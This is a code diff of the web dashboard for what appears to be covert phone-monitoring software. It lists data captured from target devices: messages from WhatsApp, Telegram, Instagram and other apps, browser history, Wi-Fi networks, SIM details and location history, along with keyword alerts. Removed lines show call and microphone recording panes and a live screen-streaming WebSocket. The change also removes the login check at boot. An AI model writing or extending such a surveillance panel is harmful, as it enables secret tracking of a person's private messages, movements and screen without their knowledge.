-          <div class="prow"><span class="k">Capacity</span><span class="v">${b.capacity||'---'} mAh</span></div>
-          <div class="prow"><span class="k">Charging</span><span class="v">${b.charging?'Yes':'No'}</span></div>
-          <div class="prow"><span class="k">Status</span><span class="v">${b.status||'—'}</span></div>
-        </div>
+      <div class="bat-big" style="color:${color}">
+        <svg viewBox="0 0 24 24"><rect x="3" y="8" width="16" height="10" rx="2"/><line x1="21" y1="12" x2="21" y2="14"/></svg>
+        <div class="pct">${pct}%</div>
+      </div>
+      <div class="card">
+        <div class="prow"><span class="k">Battery Level</span><span class="v">${pct}%</span></div>
+        <div class="prow"><span class="k">Capacity</span><span class="v">${b.capacity || '---'} mAh</span></div>
+        <div class="prow"><span class="k">Charging</span><span class="v">${b.charging ? 'Yes' : 'No'}</span></div>
+        <div class="prow"><span class="k">Status</span><span class="v">${b.status || '—'}</span></div>
       </div>`;
-  } catch(e){ $('subBody').innerHTML = emptyState('Battery', 'No data yet.'); }
+  } catch(e){ $('subBody').innerHTML = emptyState('Battery Status', 'No data yet.'); }
 }
 
+/* ─── WI-FI / BROWSER ──────────────────────────────────── */
 async function loadWifi(deviceId){
   try {
     const d = await api(`/api/devices/${deviceId}/wifi`);
     $('subBody').innerHTML = d.length ? d.map(w => `
       <div class="contact-row"><div class="contact-avatar">📶</div>
-        <div class="contact-info"><div class="n">${w.ssid}</div><div class="p">${w.bssid||''}</div></div></div>
+        <div class="contact-info"><div class="n">${w.ssid || '—'}</div><div class="p">${w.bssid || ''}</div></div></div>
     `).join('') : emptyState('Wi-Fi & Hotspot', 'No data available. Items will appear here once recorded.');
   } catch(e){ $('subBody').innerHTML = emptyState('Wi-Fi & Hotspot', 'No data available.'); }
 }
-
 async function loadBrowser(deviceId){
   try {
     const d = await api(`/api/devices/${deviceId}/browser`);
     $('subBody').innerHTML = d.length ? d.map(b => `
       <div class="contact-row"><div class="contact-avatar">🌐</div>
-        <div class="contact-info"><div class="n">${b.title||b.url}</div><div class="p">${b.url||''}</div></div></div>
+        <div class="contact-info"><div class="n">${b.title || b.url || '—'}</div><div class="p">${b.url || ''}</div></div></div>
     `).join('') : emptyState('Browser', 'Nothing captured yet.');
   } catch(e){ $('subBody').innerHTML = emptyState('Browser', 'Nothing captured yet.'); }
 }
 
-async function loadSocial(pkg){
-  return async (deviceId) => {
-    $('subBody').innerHTML = emptyState('No ' + pkg + ' data yet', 'Data captured when the app is used on the device.');
-  };
+/* ─── SOCIAL PAGES ──────────────────────────────────────── */
+const SOCIAL_LOGOS = {
+  wa:  { svg:'<svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><path d="M21 11.5a8.38 8.38 0 0 1-.9 3.8 8.5 8.5 0 0 1-7.6 4.7 8.38 8.38 0 0 1-3.8-.9L3 21l1.9-5.7a8.38 8.38 0 0 1-.9-3.8 8.5 8.5 0 0 1 4.7-7.6 8.38 8.38 0 0 1 3.8-.9h.5a8.48 8.48 0 0 1 8 8v.5z"/><path d="M16 13.5c-.3-.15-1.5-.7-1.7-.8-.2-.1-.4-.15-.5.15-.15.3-.55.8-.7.95-.15.15-.3.15-.5.05s-.85-.3-1.6-1c-.6-.55-1-1.15-1.1-1.35-.15-.2 0-.35.1-.45.1-.1.3-.3.4-.5.1-.15.15-.25.25-.45.1-.2.05-.4-.05-.55-.1-.15-.5-.65-.65-.9-.15-.25-.3-.2-.45-.2h-.4c-.15 0-.4.05-.6.3-.2.25-.8.75-.8 1.85s.8 2.15.95 2.3c.1.15 1.5 2.3 3.65 3.2 1.4.6 1.9.65 2.6.55.45-.05 1.4-.55 1.6-1.15.2-.55.2-1.05.15-1.15-.05-.1-.2-.2-.4-.3z" fill="#fff" stroke="none"/></svg>', hex:'#25D366' },
+  tg:  { svg:'<svg viewBox="0 0 24 24" fill="#fff"><path d="M22 2L11 13"/><path d="M22 2l-7 20-4-9-9-4 20-7z" fill="#fff" stroke="#fff"/></svg>', hex:'#229ED9' },
+  ig:  { svg:'<svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><rect x="3" y="3" width="18" height="18" rx="5"/><circle cx="12" cy="12" r="4"/><circle cx="17.5" cy="6.5" r="1" fill="#fff"/></svg>', hex:'#DD2A7B' },
+  tt:  { svg:'<svg viewBox="0 0 24 24" fill="#fff"><path d="M19.59 6.69a4.83 4.83 0 0 1-3.77-4.25V2h-3.45v13.67a2.89 2.89 0 0 1-5.2 1.74 2.89 2.89 0 0 1 2.31-4.64 2.93 2.93 0 0 1 .88.13V9.4a6.84 6.84 0 0 0-1-.05A6.33 6.33 0 0 0 5 20.1a6.34 6.34 0 0 0 10.86-4.43v-7a8.16 8.16 0 0 0 4.77 1.52v-3.4a4.85 4.85 0 0 1-1-.1z"/></svg>', hex:'#000' },
+  fb:  { svg:'<svg viewBox="0 0 24 24" fill="#fff"><path d="M18 2h-3a5 5 0 0 0-5 5v3H7v4h3v8h4v-8h3l1-4h-4V7a1 1 0 0 1 1-1h3z"/></svg>', hex:'#1877F2' },
+  msg: { svg:'<svg viewBox="0 0 24 24" fill="#fff"><path d="M12 2C6.5 2 2 6.1 2 11.2c0 2.9 1.5 5.5 3.8 7.2v3.5l3.5-1.9c.9.2 1.8.4 2.7.4 5.5 0 10-4.1 10-9.2S17.5 2 12 2zm1.1 12.4l-2.5-2.7-5 2.7 5.5-5.8 2.6 2.7 4.9-2.7-5.5 5.8z"/></svg>', hex:'#00B2FF' },
+};
+
+async function loadSocial(deviceId, pkg, label, logoKey){
+  try {
+    const data = await api(`/api/devices/${deviceId}/messages`);
+    const filtered = data.filter(x => (x.package || '').toLowerCase().includes(pkg));
+    const body = $('subBody'); body.innerHTML = '';
+    if(filtered.length === 0){
+      const logo = SOCIAL_LOGOS[logoKey];
+      body.innerHTML = `
+        <div class="empty">
+          <div style="width:72px;height:72px;border-radius:50%;background:${logo ? logo.hex : '#1e242d'};display:flex;align-items:center;justify-content:center;margin:0 auto 16px;overflow:hidden">${logo ? logo.svg : ''}</div>
+          <h3>No ${label} Data Yet</h3>
+          <p>Data is captured when ${label} is used on the device.</p>
+        </div>`;
+      return;
+    }
+    filtered.forEach(m => {
+      const row = document.createElement('div'); row.className = 'contact-row';
+      row.innerHTML = `<div class="contact-avatar">${(m.sender || '?').slice(0,1).toUpperCase()}</div>
+        <div class="contact-info"><div class="n">${m.sender || 'Unknown'}</div><div class="p">${(m.body || '').slice(0,80)}</div></div>`;
+      body.appendChild(row);
+    });
+  } catch(e){ $('subBody').innerHTML = emptyState('No ' + label + ' Data Yet', 'Data is captured when ' + label + ' is used on the device.'); }
 }
 
-async function loadDeleted(deviceId){
-  $('subBody').innerHTML = emptyState('Deleted Items', 'Nothing recovered yet.');
-}
-async function loadCallRec(deviceId){
-  $('subBody').innerHTML = emptyState('Call Recordings', 'No recordings yet.');
-}
-async function loadMicRec(deviceId){
-  $('subBody').innerHTML = emptyState('Mic Recordings', 'No recordings yet.');
-}
-
-async function loadSimInfo(deviceId){
+/* ─── SIM ───────────────────────────────────────────────── */
+async function loadSim(deviceId){
   try {
     const d = await api(`/api/devices/${deviceId}/sim`);
     $('subBody').innerHTML = `
-      <div class="card"><div class="prow"><span class="k">SIM Slot 1</span><span class="v">${d.sim1||'—'}</span></div>
-      <div class="prow"><span class="k">SIM Slot 2</span><span class="v">${d.sim2||'No SIM'}</span></div>
-      <div class="prow"><span class="k">Network Operator</span><span class="v">${d.network||'—'}</span></div></div>`;
+      <div class="sim-card">
+        <div class="sim-icon" style="background:#122344">
+          <svg viewBox="0 0 24 24" stroke="#2f7cff"><rect x="4" y="2" width="16" height="20" rx="2"/><line x1="9" y1="7" x2="9" y2="7.01"/><line x1="12" y1="7" x2="12" y2="7.01"/><line x1="15" y1="7" x2="15" y2="7.01"/></svg>
+        </div>
+        <div><div class="sim-label">SIM Slot 1</div><div class="sim-value">${d.sim1 || '—'}</div></div>
+      </div>
+      <div class="sim-card">
+        <div class="sim-icon" style="background:#12301f">
+          <svg viewBox="0 0 24 24" stroke="#22c55e"><rect x="4" y="2" width="16" height="20" rx="2"/><line x1="9" y1="7" x2="9" y2="7.01"/><line x1="12" y1="7" x2="12" y2="7.01"/><line x1="15" y1="7" x2="15" y2="7.01"/></svg>
+        </div>
+        <div><div class="sim-label">SIM Slot 2</div><div class="sim-value">${d.sim2 || 'No SIM / Single SIM device'}</div></div>
+      </div>
+      <div class="sim-card">
+        <div class="sim-icon" style="background:#3a2f0a">
+          <svg viewBox="0 0 24 24" stroke="#f5b800"><path d="M5 12.55a11 11 0 0 1 14 0"/><path d="M1.42 9a16 16 0 0 1 21.16 0"/><path d="M8.53 16.11a6 6 0 0 1 6.95 0"/><line x1="12" y1="20" x2="12" y2="20.01"/></svg>
+        </div>
+        <div><div class="sim-label">Network Operator</div><div class="sim-value">${d.network || '—'}</div></div>
+      </div>`;
   } catch(e){ $('subBody').innerHTML = emptyState('SIM Info', 'No data yet.'); }
 }
 
+/* ─── GEO / KEYWORDS ────────────────────────────────────── */
 async function loadGeo(deviceId){
   try {
-    const d = await api(`/api/devices/${deviceId}/locations`);
-    $('subBody').innerHTML = d.length ? d.map(l => `
-      <div class="contact-row"><div class="contact-avatar">📍</div>
-        <div class="contact-info"><div class="n">${l.lat.toFixed(5)}, ${l.lng.toFixed(5)}</div><div class="p">±${Math.round(l.accuracy||0)}m · ${(l.ts||'').slice(0,16)}</div></div></div>
-    `).join('') : emptyState('Geofencing Alerts', 'No geofencing alerts.');
-  } catch(e){ $('subBody').innerHTML = emptyState('Geofencing Alerts', 'No geofencing alerts.'); }
+    const data = await api(`/api/devices/${deviceId}/locations`);
+    const body = $('subBody'); body.innerHTML = '';
+    if(!data || data.length === 0){ body.innerHTML = emptyState('Geofencing Alerts', 'No geofencing alerts'); return; }
+    data.slice(0, 50).forEach(l => {
+      const row = document.createElement('div'); row.className = 'contact-row';
+      row.innerHTML = `<div class="contact-avatar">📍</div>
+        <div class="contact-info"><div class="n">${(l.lat || 0).toFixed(5)}, ${(l.lng || 0).toFixed(5)}</div>
+        <div class="p">±${Math.round(l.accuracy || 0)}m · ${(l.ts || '').slice(0,16)}</div></div>`;
+      body.appendChild(row);
+    });
+  } catch(e){ $('subBody').innerHTML = emptyState('Geofencing Alerts', 'No geofencing alerts'); }
 }
-
 async function loadKeywords(deviceId){
   $('subBody').innerHTML = `
     <div class="search"><input placeholder="Add keyword..." id="kwInput"></div>
-    <div style="padding:0 12px 12px"><button class="btn" onclick="addKeyword('${deviceId}')">Add</button></div>
+    <div style="padding:0 12px 12px"><button style="width:100%;padding:13px;border-radius:10px;background:#2f7cff;color:#fff;font-weight:600" onclick="addKeyword('${deviceId}')">Add</button></div>
     <div class="empty"><svg viewBox="0 0 24 24"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg><h3>No keyword matches yet</h3><p>Add keywords to be alerted when they appear.</p></div>`;
 }
 function addKeyword(deviceId){
-  const kw = $('kwInput')?.value?.trim();
-  if(!kw) return;
+  const kw = $('kwInput')?.value?.trim(); if(!kw) return;
   sendCommand(deviceId, 'add_keyword', {keyword: kw});
   toast('Keyword added: ' + kw);
+  $('kwInput').value = '';
 }
 
-function emptyState(title, subtitle){
-  return `<div class="empty"><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><path d="M9.09 9a3 3 0 0 1 5.83 1c0 2-3 3-3 3"/><line x1="12" y1="17" x2="12" y2="17.01"/></svg><h3>${title}</h3><p>${subtitle}</p></div>`;
-}
-
-/* ─── WS dashboard ────────────────────────────────────────── */
-function connectDashboardWS(){
-  if(state.ws){ try{state.ws.close();}catch(e){} }
-  try {
-    state.ws = new WebSocket(WS_BASE + '/ws/dashboard');
-    state.ws.onmessage = (ev) => {
-      let msg; try { msg = JSON.parse(ev.data); } catch(e){ return; }
-      if(msg.type === 'frame' && msg.device_id === state.vncDeviceId){
-        const img = $('vncFrame').querySelector('img');
-        const b64 = 'data:image/jpeg;base64,' + msg.jpeg_b64;
-        if(img){ img.src = b64; }
-        else { $('vncFrame').innerHTML = `<img src="${b64}">`; }
-      }
-    };
-    state.ws.onclose = () => { setTimeout(connectDashboardWS, 3000); };
-  } catch(e){}
-}
-
-/* ─── boot ────────────────────────────────────────────────── */
+/* ─── BOOT ──────────────────────────────────────────────── */
 (async function boot(){
-  try {
-    const me = await api('/api/auth/me');
-    state.role = me.role; state.name = me.name;
-    hide('login'); show('devicesPage');
-    loadDevices();
-    connectDashboardWS();
-  } catch(e){ /* not logged in — stay on login */ }
+  show('detailPage');
+  await loadDevices();
+  if(state.devices.length){
+    const pick = state.devices.find(d => d.status === 'online') || state.devices[0];
+    selectDevice(pick.id);
+  } else {
+    state.currentDevice = null;
+    updateDevicePicker();
+    renderDetail();
+  }
+  setInterval(loadDevices, 5000);
 })();
 </script>
 </body>
